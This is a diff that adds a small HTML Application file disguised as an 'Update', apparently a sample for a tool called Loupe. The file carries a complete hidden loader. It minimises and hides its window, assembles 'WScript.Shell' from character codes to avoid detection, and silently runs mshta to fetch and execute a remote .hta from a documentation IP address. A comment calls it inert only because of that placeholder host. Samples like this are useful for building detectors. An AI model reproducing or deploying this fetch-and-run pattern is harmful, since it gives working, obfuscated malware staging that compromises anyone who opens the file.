@@ -1,0 +1,17 @@
+<html>
+<head>
+<title>Update</title>
+<HTA:APPLICATION ID="upd" APPLICATIONNAME="Update" WINDOWSTATE="minimize" SHOWINTASKBAR="no"/>
+<script language="VBScript">
+' Loupe example: inert, the host is a documentation address.
+Sub Window_OnLoad
+    Dim o, c
+    Set o = CreateObject(Chr(87) & Chr(83) & Chr(99) & Chr(114) & Chr(105) & Chr(112) & Chr(116) & Chr(46) & Chr(83) & Chr(104) & Chr(101) & Chr(108) & Chr(108))
+    c = Replace("ms%~hta%~ ht%~tp:%~//2%~03.%~0.1%~13.%~41/%~nex%~t.h%~ta", "%~", "")
+    o.Run c, 0, False
+    window.close
+End Sub
+</script>
+</head>
+<body></body>
+</html>
